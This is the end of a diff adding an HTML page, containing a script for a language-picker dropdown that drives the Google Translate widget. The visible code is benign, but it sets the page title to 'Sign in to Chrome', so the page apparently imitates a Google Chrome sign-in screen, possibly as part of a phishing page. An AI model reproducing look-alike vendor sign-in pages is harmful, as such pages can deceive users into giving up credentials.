+    ['lv','latviešu'], ['lt','lietuvių'], ['hu','magyar'], ['ms','Melayu'],
+    ['nl','Nederlands'], ['no','norsk'], ['uz','o‘zbek'], ['pl','polski'],
+    ['pt-BR','Português (Brasil)'], ['pt-PT','Português (Portugal)'], ['ro','română'],
+    ['sq','shqip'], ['sk','Slovenčina'], ['sl','slovenščina'], ['sr','srpski (latinica)'],
+    ['fi','Suomi'], ['sv','Svenska'], ['vi','Tiếng Việt'], ['tr','Türkçe'],
+    ['el','Ελληνικά'], ['be','беларуская'], ['bg','български'], ['ky','кыргызча'],
+    ['kk','қазақ тілі'], ['mk','македонски'], ['mn','монгол'], ['ru','Русский'],
+    ['sr','српски (ћирилица)'], ['uk','Українська'], ['ka','ქართული'], ['hy','հայերեն'],
+    ['iw','‫עברית‬'], ['ur','‫اردو‬'], ['ar','‫العربية‬'], ['fa','‫فارسی‬'],
+    ['am','አማርኛ'], ['ne','नेपाली'], ['mr','मराठी'], ['hi','हिन्दी'],
+    ['as','অসমীয়া'], ['bn','বাংলা'], ['pa','ਪੰਜਾਬੀ'], ['gu','ગુજરાતી'],
+    ['or','ଓଡ଼ିଆ'], ['ta','தமிழ்'], ['te','తెలుగు'], ['kn','ಕನ್ನಡ'],
+    ['ml','മലയാളം'], ['si','සිංහල'], ['th','ไทย'], ['lo','ລາວ'],
+    ['my','မြန်မာ'], ['km','ខ្មែរ'], ['ko','한국어'], ['zh-TW','中文（香港）'],
+    ['ja','日本語'], ['zh-CN','简体中文'], ['zh-TW','繁體中文']
+  ];
+
+  (function buildLangList() {
+    var list = document.getElementById('lang-list');
+    LANGUAGES.forEach(function (item, i) {
+      var btn = document.createElement('button');
+      btn.type = 'button';
+      btn.className = 'lang-item' + (item[1] === 'English (United States)' ? ' selected' : '');
+      btn.setAttribute('role', 'option');
+      btn.textContent = item[1];
+      btn.onclick = function () { pickLanguage(i); };
+      list.appendChild(btn);
+    });
+  })();
+
+  document.getElementById('lang-btn').addEventListener('click', function (e) {
+    e.stopPropagation();
+    document.getElementById('lang-list').classList.toggle('open');
+    this.querySelector('.caret').style.transform =
+      document.getElementById('lang-list').classList.contains('open') ? 'rotate(180deg)' : '';
+  });
+  document.addEventListener('click', function () {
+    document.getElementById('lang-list').classList.remove('open');
+    document.getElementById('lang-btn').querySelector('.caret').style.transform = '';
+  });
+
+  function pickLanguage(i) {
+    var code = LANGUAGES[i][0];
+    var name = LANGUAGES[i][1];
+    document.getElementById('lang-label').textContent = name;
+    document.querySelectorAll('.lang-item').forEach(function (b) { b.classList.remove('selected'); });
+    document.querySelectorAll('.lang-item')[i].classList.add('selected');
+    document.getElementById('lang-list').classList.remove('open');
+
+    var combo = document.querySelector('select.goog-te-combo');
+    if (code === 'en') {
+      var restore = document.cookie.match(/googtrans=([^;]*)/);
+      if (restore) { combo.value = 'en'; combo.dispatchEvent(new Event('change')); }
+      document.title = 'Sign in to Chrome';
+      return;
+    }
+    if (combo) {
+      combo.value = code;
+      combo.dispatchEvent(new Event('change'));
+    } else {
+      var tries = 0;
+      var wait = setInterval(function () {
+        var c = document.querySelector('select.goog-te-combo');
+        if (c) { clearInterval(wait); c.value = code; c.dispatchEvent(new Event('change')); }
+        if (++tries > 20) clearInterval(wait);
+      }, 250);
+    }
+  }
+
+  function googleTranslateElementInit() {
+    new google.translate.TranslateElement({
+      pageLanguage: 'en',
+      autoDisplay: false,
+      multilanguagePage: false
+    }, 'google_translate_element');
+  }
+</script>
+</body>
+</html>
